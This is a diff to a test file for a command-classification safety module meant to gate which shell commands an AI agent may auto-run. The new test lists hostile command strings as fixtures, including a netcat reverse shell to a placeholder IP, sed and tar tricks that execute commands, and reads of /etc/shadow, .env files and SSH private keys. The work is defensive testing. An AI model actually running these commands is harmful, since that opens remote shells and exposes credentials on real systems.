@@ -5,6 +5,7 @@ import {
   autoRunLabel,
   classifyCommand,
   commandSummary,
+  commandTargetsSecret,
   isDangerousCommand,
   READ_ONLY_COMMANDS,
 } from "../src/ai-safety.ts";
@@ -150,4 +151,39 @@ test("every read-only filter is a bare program name", () => {
     assert.ok(!name.includes(" "), name);
     assert.equal(name, name.trim());
   }
+});
+
+test("hardened command classification blocks mutating flag bypasses and secret reads", () => {
+  for (const command of [
+    "echo x > /dev/null_extra",
+    "iptables -L -A INPUT -j DROP",
+    "sed -ni 's/a/b/' /etc/hosts",
+    "sed '1e id' /etc/hosts",
+    "sed 's/a/b/e' /etc/hosts",
+    "sed '1w /tmp/out' /etc/hosts",
+    "tar --checkpoint-action=exec=id -tf a.tar",
+    "tar -xf test.tar",
+    "mount /dev/sda1 /mnt",
+    "nc -e /bin/sh 1.2.3.4 4444",
+    "curl -o/tmp/x https://example.com",
+    "curl -XPOST https://example.com",
+    "wget https://example.com/file",
+    "openssl x509 -in /etc/ssl/cert.pem -out /tmp/x",
+    "git branch -D main",
+    "git tag v9.9.9",
+  ]) {
+    assert.notEqual(classifyCommand(command), "read", command);
+  }
+  assert.equal(classifyCommand("iptables -L -n"), "read");
+  assert.equal(classifyCommand("mount"), "read");
+  assert.equal(classifyCommand("mount -l"), "read");
+  assert.equal(classifyCommand("nc -zv 127.0.0.1 80"), "read");
+  assert.equal(classifyCommand("wget --spider https://example.com"), "read");
+
+  assert.equal(commandTargetsSecret("cat /etc/shadow"), true);
+  assert.equal(commandTargetsSecret("cat /srv/app/.env"), true);
+  assert.equal(commandTargetsSecret("cat ~/.ssh/id_ed25519"), true);
+  assert.equal(commandTargetsSecret("cat /etc/nginx/ssl/site.key"), true);
+  assert.equal(commandTargetsSecret("openssl x509 -noout -text -in /etc/ssl/cert.pem"), false);
+  assert.equal(commandTargetsSecret("cat /etc/nginx/nginx.conf"), false);
 });
